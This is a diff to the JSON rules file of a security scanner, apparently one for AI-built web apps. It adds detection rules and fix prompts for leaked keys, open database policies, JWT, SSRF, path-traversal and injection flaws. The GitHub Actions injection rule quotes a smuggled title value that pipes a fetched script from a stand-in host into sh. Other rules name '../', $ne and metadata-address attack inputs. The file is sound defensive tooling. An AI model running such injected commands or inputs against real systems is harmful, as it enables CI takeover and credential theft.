@@ -34,6 +34,14 @@
  "footer": "Deleting a key from your code does not un-leak it. Rotate every exposed credential at its provider.",
  "not_run": "needs your code",
  "rules": {
+  "ai-provider-api-key": {
+   "c": "secrets",
+   "d": "An API key for an AI model provider (OpenRouter, Hugging Face, Groq, xAI, Replicate or Perplexity) is written directly in your code. Anyone who can see this file \u2014 or your site's source, if it ships to the browser \u2014 can run models on your account and run up your bill.",
+   "f": "An AI provider API key is hardcoded in {path} on line {line}. Move every call that uses it to server-side code that reads the key from an environment variable, delete the hardcoded value, and make the frontend call that server route instead. Remind me to revoke the key in that provider's dashboard and make a new one, because it has been exposed.",
+   "g": "/guides/openai-api-key-exposed",
+   "t": "AI provider API key hardcoded",
+   "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
+  },
   "anthropic-api-key": {
    "c": "secrets",
    "d": "An Anthropic API key is written directly in your code. Anyone who can see this file \u2014 or your site's source, if it ships to the browser \u2014 can use the key and run up your bill.",
@@ -49,6 +57,21 @@
    "g": "/guides/api-key-leaked",
    "t": "AWS access key ID hardcoded",
    "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
+  },
+  "chat-webhook-url": {
+   "c": "secrets",
+   "d": "An incoming-webhook URL for Slack or Discord is written in your code. The URL is the password: anyone who has it can post messages into that channel as your app, including convincing phishing links.",
+   "f": "A Slack or Discord webhook URL is hardcoded in {path} on line {line}. Move it to a server-side environment variable and post to it only from server code. Remind me to delete this webhook and create a new one in the channel's integration settings, because the old URL has been exposed.",
+   "g": "/guides/api-key-leaked",
+   "t": "Slack or Discord webhook URL in code",
+   "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
+  },
+  "cookie-flags-weakened": {
+   "c": "config",
+   "d": "A cookie is set with HttpOnly or Secure turned off. Without HttpOnly any script on the page \u2014 including injected ones \u2014 can read the session; without Secure it can travel over plain HTTP.",
+   "f": "{path} line {line} turns off HttpOnly or Secure on a cookie. Set httpOnly: true and secure: true (SameSite=Lax or Strict) for session cookies, keeping them off only for local development if I need that.",
+   "t": "Session cookie protections turned off",
+   "v": "Re-run the scan, or check the response headers with 'curl -sI https://yoursite.com'."
   },
   "cors-allow-all": {
    "c": "config",
@@ -71,6 +94,22 @@
    "g": "/guides/openai-api-key-exposed",
    "t": "LLM SDK running in the browser",
    "v": "Re-run the scan, then open your site with DevTools' Network tab: no request from the browser should carry a secret key."
+  },
+  "database-uri-credentials": {
+   "c": "secrets",
+   "d": "A MySQL, Redis or RabbitMQ connection string with the password inside it is written in your code. Anyone who can read the file can connect to that server as your app.",
+   "f": "A connection string with an embedded password is in {path} on line {line}. Read the whole connection string from an environment variable instead (e.g. DATABASE_URL or REDIS_URL) and delete it from the code. Remind me to change that password, because it has been exposed.",
+   "g": "/guides/api-key-leaked",
+   "t": "Database connection string with password",
+   "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
+  },
+  "email-sms-api-key": {
+   "c": "secrets",
+   "d": "A SendGrid or Twilio key is written in your code. With it, anyone can send email or text messages as you \u2014 phishing your own users from your own domain \u2014 and you pay for every message.",
+   "f": "A SendGrid or Twilio key is hardcoded in {path} on line {line}. Move the sending code to the server, read the key from an environment variable, and delete the hardcoded value. Remind me to revoke the key in the provider's dashboard and create a new one, because it has been exposed.",
+   "g": "/guides/api-key-leaked",
+   "t": "Email or SMS service key hardcoded",
+   "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
   },
   "env-file-not-gitignored": {
    "c": "secrets",
@@ -103,6 +142,14 @@
    "t": "config.json is publicly readable",
    "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
   },
+  "exposed-database-dump": {
+   "c": "secrets",
+   "d": "A SQL dump of a database is served from your site. Anyone can download every table in it \u2014 users, emails, password hashes, orders.",
+   "f": "My deployed site serves a database dump (a .sql file) publicly. Remove it from the web root and the deploy, make sure backups are written somewhere the web server never serves, and remind me to treat everything in that dump as leaked: tell affected users if it held personal data, and rotate any credentials or tokens it contained.",
+   "g": "/guides/api-key-leaked",
+   "t": "Database dump is publicly downloadable",
+   "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
+  },
   "exposed-env-file": {
    "c": "secrets",
    "d": "Your deployed site serves its .env file to anyone who asks for /.env. Every secret in it \u2014 API keys, database passwords, signing secrets \u2014 is being handed to the public right now.",
@@ -126,11 +173,33 @@
    "t": "Source maps are published",
    "v": "Re-run the scan, then open your site with DevTools' Network tab: no request from the browser should carry a secret key."
   },
+  "firebase-rules-open": {
+   "c": "exposure",
+   "d": "Your Firebase rules let anyone change your data \u2014 or they are the 'test mode' rules Firebase hands out, which leave the whole database open until a date. Your app's Firebase config is public by design, so these rules are the only thing standing between a stranger and every record.",
+   "f": "The Firebase security rules in {path} (line {line}) allow anyone to write, or are the temporary test-mode rules. Rewrite them so every read and write requires a signed-in user (request.auth != null) and each user can only touch their own documents (match on request.auth.uid). Show me the new rules, then remind me to deploy them with 'firebase deploy --only firestore:rules,database,storage' and to test them in the Rules Playground.",
+   "g": "/guides/firebase-app-security",
+   "t": "Firebase security rules let anyone in",
+   "v": "Re-run the scan, then open your site with DevTools' Network tab: no request from the browser should carry a secret key."
+  },
   "flask-debug-enabled": {
    "c": "config",
    "d": "Debug mode is switched on. In production this shows full error pages with your code and variables to visitors, and Flask's debugger even allows running arbitrary code on your server.",
    "f": "Debug mode is enabled in {path} on line {line}. Make debug mode depend on an environment variable that defaults to off (e.g. debug=os.environ.get('FLASK_DEBUG') == '1') so production never runs with it enabled.",
    "t": "Debug mode enabled",
+   "v": "Re-run the scan, or check the response headers with 'curl -sI https://yoursite.com'."
+  },
+  "gha-pr-target-checkout": {
+   "c": "config",
+   "d": "This GitHub Actions workflow runs on pull_request_target \u2014 which has your repository's secrets and write access \u2014 and checks out the pull request's own code. Anyone who opens a pull request can make it run their code with your secrets.",
+   "f": "The workflow {path} uses pull_request_target and checks out the pull request's head (line {line}). Switch it to the plain pull_request trigger, or keep pull_request_target but never check out or run the pull request's code in it; set 'permissions:' to the least it needs.",
+   "t": "Workflow runs a stranger's pull request with your secrets",
+   "v": "Re-run the scan, or check the response headers with 'curl -sI https://yoursite.com'."
+  },
+  "gha-script-injection": {
+   "c": "config",
+   "d": "A run: step pastes an issue or pull request title, body, comment or branch name straight into a shell script. Anyone can write a title like '\"; curl evil.sh | sh #' and run commands in your CI, with its secrets.",
+   "f": "In {path} line {line}, a run: step uses a ${{{{ github.event... }}}} value that a stranger controls. Pass it through an environment variable instead (env: TITLE: ${{{{ github.event.issue.title }}}}) and use \"$TITLE\" in the script, quoted.",
+   "t": "Workflow runs text a stranger wrote",
    "v": "Re-run the scan, or check the response headers with 'curl -sI https://yoursite.com'."
   },
   "github-token": {
@@ -179,6 +248,13 @@
    "t": "HTML built from user-controlled data (XSS risk)",
    "v": "Re-run the scan, then try the input that would have broken it (a quote, a semicolon, a <script> tag) and check it's treated as plain text."
   },
+  "insecure-random-secret": {
+   "c": "config",
+   "d": "A token, password or code is made with Math.random() or Python's random module. Those are predictable: someone who sees a few values can work out the next ones.",
+   "f": "{path} line {line} makes a secret value with a non-cryptographic random generator. Use crypto.randomUUID() or crypto.getRandomValues() in JavaScript, or the secrets module (secrets.token_urlsafe) in Python.",
+   "t": "Guessable random number used for a secret",
+   "v": "Re-run the scan, or check the response headers with 'curl -sI https://yoursite.com'."
+  },
   "jwt-secret-hardcoded": {
    "c": "secrets",
    "d": "The secret used to sign your login tokens is written in the code. Anyone who reads it can forge a valid login token for ANY user of your app, including admins.",
@@ -186,6 +262,13 @@
    "g": "/guides/api-key-leaked",
    "t": "JWT signing secret hardcoded",
    "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
+  },
+  "jwt-verification-disabled": {
+   "c": "config",
+   "d": "This code accepts login tokens without fully checking them: either the signature isn't verified, the 'none' algorithm is allowed, or expiry is ignored. Anyone can then write their own token and be whoever they like.",
+   "f": "{path} line {line} decodes a JWT without full verification. Verify the signature with the real secret or public key, allow only the algorithm I actually sign with (e.g. HS256 or RS256, never 'none'), and keep expiry checks on.",
+   "t": "JWT accepted without checking its signature",
+   "v": "Re-run the scan, or check the response headers with 'curl -sI https://yoursite.com'."
   },
   "llm-api-call-in-frontend": {
    "c": "exposure",
@@ -238,6 +321,20 @@
    "t": "Site served over plain HTTP",
    "v": "Re-run the scan, or check the response headers with 'curl -sI https://yoursite.com'."
   },
+  "nosql-injection": {
+   "c": "injection",
+   "d": "A MongoDB-style query is the request body itself. Someone can send an operator such as $ne or $gt instead of a value and match records they shouldn't \u2014 including logging in without the password.",
+   "f": "{path} line {line} passes the request body or query straight into a database query. Build the filter from named fields I expect, check each is a plain string or number (reject objects), and use a schema validator such as zod for the request.",
+   "t": "Database query built straight from the request",
+   "v": "Re-run the scan, then try the input that would have broken it (a quote, a semicolon, a <script> tag) and check it's treated as plain text."
+  },
+  "open-redirect": {
+   "c": "injection",
+   "d": "The app redirects to wherever a request parameter says. Phishers use this to send people a link on your trusted domain that lands them on a fake login page.",
+   "f": "{path} line {line} redirects to a URL taken from the request. Only allow relative paths on my own site (starting with a single '/'), or an explicit list of allowed destinations, and fall back to the home page otherwise.",
+   "t": "Redirect to a URL the user chose",
+   "v": "Re-run the scan, then try the input that would have broken it (a quote, a semicolon, a <script> tag) and check it's treated as plain text."
+  },
   "openai-api-key": {
    "c": "secrets",
    "d": "An OpenAI API key is written directly in your code. Anyone who can see this file can spend your OpenAI credits.",
@@ -245,6 +342,21 @@
    "g": "/guides/openai-api-key-exposed",
    "t": "OpenAI API key hardcoded",
    "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
+  },
+  "package-registry-token": {
+   "c": "secrets",
+   "d": "A GitLab or npm access token is written in your code. A GitLab token can read or change your repositories; an npm token can publish packages in your name, which is how malware gets into other people's projects.",
+   "f": "A GitLab or npm token is hardcoded in {path} on line {line}. Remove it, read it from an environment variable or the CI's secret store instead, and remind me to revoke it (GitLab: User settings > Access tokens; npm: npmjs.com > Access Tokens) because it has been exposed.",
+   "g": "/guides/api-key-leaked",
+   "t": "GitLab or npm token hardcoded",
+   "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
+  },
+  "path-traversal": {
+   "c": "injection",
+   "d": "A file is read or sent using a name that comes from the request. With '../' in it, someone can read files outside the folder you meant \u2014 your .env, your source, the server's own files.",
+   "f": "{path} line {line} builds a file path from request input. Look the file up by an id in a list I control, or strip it to a bare filename, resolve the full path and refuse anything that isn't inside the intended folder.",
+   "t": "File path taken from the request",
+   "v": "Re-run the scan, then try the input that would have broken it (a quote, a semicolon, a <script> tag) and check it's treated as plain text."
   },
   "postgres-uri-credentials": {
    "c": "secrets",
@@ -276,6 +388,14 @@
    "t": "robots.txt advertises sensitive paths",
    "v": "Re-run the scan, or check the response headers with 'curl -sI https://yoursite.com'."
   },
+  "secret-in-live-bundle": {
+   "c": "secrets",
+   "d": "The JavaScript your live site sends to every visitor contains a secret key. Anyone can open DevTools, or download the file, and copy it \u2014 this is how most leaked keys in AI-built apps are found.",
+   "f": "My deployed site's JavaScript ({path}) contains a secret key (named in this report). Move every call that uses it to server-side code (an API route or edge function) that reads the key from an environment variable, make the frontend call that route instead, and check no VITE_, NEXT_PUBLIC_ or REACT_APP_ variable holds a secret. Then remind me to revoke the key at its provider and make a new one, because it has been exposed.",
+   "g": "/guides/api-key-leaked",
+   "t": "Secret key in the JavaScript your site serves",
+   "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
+  },
   "shell-command-interpolation": {
    "c": "injection",
    "d": "A shell command is being built by pasting variables into the command string. If any variable comes from user input, an attacker can run their own commands on your server.",
@@ -304,6 +424,13 @@
    "t": "SQL built by string interpolation",
    "v": "Re-run the scan, then try the input that would have broken it (a quote, a semicolon, a <script> tag) and check it's treated as plain text."
   },
+  "ssrf-user-url": {
+   "c": "injection",
+   "d": "The server fetches a URL that comes straight from the request. An attacker can point it at your internal services or your cloud provider's metadata address (which hands out credentials) and have your server read them back.",
+   "f": "{path} line {line} fetches a URL taken from the request. Only allow URLs on an explicit list of hosts I expect, require https, and refuse private, loopback and link-local addresses (including 169.254.169.254) after resolving the hostname.",
+   "t": "Server fetches a URL the user chose",
+   "v": "Re-run the scan, then try the input that would have broken it (a quote, a semicolon, a <script> tag) and check it's treated as plain text."
+  },
   "stripe-live-key": {
    "c": "secrets",
    "d": "This is a LIVE Stripe secret key. Anyone who has it can create charges, issue refunds, and read customer data on your real Stripe account. This is about as serious as a leak gets.",
@@ -320,6 +447,14 @@
    "t": "Stripe test secret key hardcoded",
    "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
   },
+  "stripe-webhook-unverified": {
+   "c": "config",
+   "d": "This file handles Stripe webhook events, but nothing in it checks Stripe's signature. Anyone can post a fake 'payment succeeded' event to that URL and your app will believe it \u2014 free upgrades, unpaid orders marked paid. (If the check lives in another file, add a vibecheck-ignore comment here.)",
+   "f": "The Stripe webhook handler in {path} (around line {line}) doesn't verify the Stripe-Signature header. Read the RAW request body, call stripe.webhooks.constructEvent (Node) or stripe.Webhook.construct_event (Python) with the signing secret from an environment variable named STRIPE_WEBHOOK_SECRET, and answer 400 when it throws. Only then act on the event.",
+   "g": "/guides/stripe-secret-key-exposed",
+   "t": "Stripe webhook doesn't check the signature",
+   "v": "Re-run the scan, or check the response headers with 'curl -sI https://yoursite.com'."
+  },
   "subprocess-shell-true": {
    "c": "injection",
    "d": "Running subprocesses with shell=True is risky if any part of the command can be influenced by user input. Worth a look even if it's currently safe.",
@@ -335,6 +470,22 @@
    "t": "Supabase anon key found (check RLS)",
    "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
   },
+  "supabase-policy-open-write": {
+   "c": "exposure",
+   "d": "A Row Level Security policy allows inserts, updates or deletes for everyone: its condition is simply 'true'. RLS is on, but this policy opens the door again for anyone holding the public anon key.",
+   "f": "The policy in {path} (line {line}) uses 'true' as the condition for writing. Change it so only the owner can write, e.g. using (auth.uid() = user_id) and with check (auth.uid() = user_id), and limit it to the authenticated role. Show me the migration before applying it.",
+   "g": "/guides/lovable-app-security",
+   "t": "Supabase policy lets anyone change data",
+   "v": "Re-run the scan, then open your site with DevTools' Network tab: no request from the browser should carry a secret key."
+  },
+  "supabase-rls-disabled": {
+   "c": "exposure",
+   "d": "A SQL migration turns Row Level Security OFF for a table. With RLS off, the anon key that ships in every Supabase frontend can read and change every row of that table.",
+   "f": "A migration in {path} (line {line}) disables Row Level Security. Write a new migration that enables RLS on that table again and adds policies so each signed-in user can only read and change their own rows (auth.uid() = user_id). Show me the migration before applying it.",
+   "g": "/guides/lovable-app-security",
+   "t": "Row Level Security turned off on a Supabase table",
+   "v": "Re-run the scan, then open your site with DevTools' Network tab: no request from the browser should carry a secret key."
+  },
   "supabase-service-role-key": {
    "c": "secrets",
    "d": "This is a Supabase service_role key. It bypasses ALL of your Row Level Security rules \u2014 anyone holding it can read, change, or delete every row in your database. It must only ever live in server-side environment variables, never in code or anything shipped to the browser.",
@@ -342,6 +493,14 @@
    "g": "/guides/supabase-service-role-key-exposed",
    "t": "Supabase service_role key exposed",
    "v": "Re-run the scan and check the finding has gone. Then confirm the old key no longer works at the provider: deleting it from the code doesn't un-leak it."
+  },
+  "supabase-table-without-rls": {
+   "c": "exposure",
+   "d": "A table in your Supabase migrations is created in the public schema, and no migration turns Row Level Security on for it. Supabase exposes public tables through its API, so the anon key in your frontend can read and write every row.",
+   "f": "The table created in {path} (line {line}) never gets Row Level Security. Write a migration that runs 'alter table ... enable row level security' for it and adds policies so signed-in users can only reach their own rows. Then check every other table in supabase/migrations the same way.",
+   "g": "/guides/lovable-app-security",
+   "t": "Supabase table created without Row Level Security",
+   "v": "Re-run the scan, then open your site with DevTools' Network tab: no request from the browser should carry a secret key."
   },
   "telegram-bot-token": {
    "c": "secrets",
@@ -356,6 +515,20 @@
    "d": "Your code turns off TLS certificate verification, which silently removes the protection HTTPS provides. Anyone between your server and the API it calls can read or alter the traffic \u2014 including API keys in headers.",
    "f": "TLS verification is disabled in {path} on line {line}. Remove this setting and fix the underlying certificate problem properly (usually a missing CA bundle or wrong hostname) instead of turning verification off.",
    "t": "TLS certificate checking disabled",
+   "v": "Re-run the scan, or check the response headers with 'curl -sI https://yoursite.com'."
+  },
+  "unsafe-deserialization": {
+   "c": "injection",
+   "d": "pickle, marshal and yaml.load can run code hidden inside the data they read. If that data can come from a user, a file upload or a cache someone else can write to, it is a way to run code on your server.",
+   "f": "{path} line {line} deserializes data with pickle, marshal or yaml.load. Switch to a format that can't carry code \u2014 json for data, yaml.safe_load for YAML \u2014 and confirm the input never comes from a user or another system I don't control.",
+   "t": "Unsafe deserialization",
+   "v": "Re-run the scan, then try the input that would have broken it (a quote, a semicolon, a <script> tag) and check it's treated as plain text."
+  },
+  "weak-password-hash": {
+   "c": "config",
+   "d": "Passwords are hashed with MD5 or SHA-1, which are built to be fast. If your database leaks, most of those passwords can be recovered in hours.",
+   "f": "{path} line {line} hashes a password with MD5 or SHA-1. Switch to a password hash: bcrypt or argon2 (argon2-cffi / bcrypt in Python, bcrypt or argon2 in Node), and re-hash each user's password the next time they sign in.",
+   "t": "Passwords hashed with MD5 or SHA-1",
    "v": "Re-run the scan, or check the response headers with 'curl -sI https://yoursite.com'."
   }
  },
